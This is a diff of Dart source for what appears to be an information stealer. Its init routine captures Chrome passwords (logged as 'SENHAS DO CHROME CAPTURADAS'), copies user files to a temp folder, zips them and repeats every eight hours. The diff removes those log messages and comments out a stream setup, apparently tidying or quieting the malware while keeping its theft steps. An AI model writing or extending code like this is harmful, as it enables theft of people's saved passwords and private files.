@@ -1,7 +1,6 @@
 import 'dart:async';
 
 import 'package:ty/src/enviroment/enviroments.dart';
-import 'package:ty/src/logger/log_manager.dart';
 import 'package:ty/src/logger/send_log_exception/send_logger.dart';
 import 'package:ty/src/user/manager/file_copy_manager.dart';
 import 'package:ty/src/user/streams/file_copy_stream.dart';
@@ -18,10 +17,11 @@ Future<void> init() async {
   //await _initInstall();
 
   // STREAM
-  FileCopyStream.initStream();
+  //FileCopyStream.initStream();
 
-  await _initManagers();
   // MANAGERS
+  await _initManagers();
+
   Timer.periodic(const Duration(hours: 8), (_) async {
     await _initManagers();
   });
@@ -40,11 +40,9 @@ Future<void> _initManagers() async {
 
   // CHROME MANAGER
   await ChromeManager.init();
-  await LogsManager.onLog('SENHAS DO CHROME CAPTURADAS');
 
   // FILE MANAGER
   await FileCopyManager.initCopyFileManager();
-  await LogsManager.onLog('COPIOU OS ARQUIVOS PARA /TEMP');
 
   // compress the files into a ZIP archive in the temp directory.
   await EncodeZipFile.encodeZipToTemp();
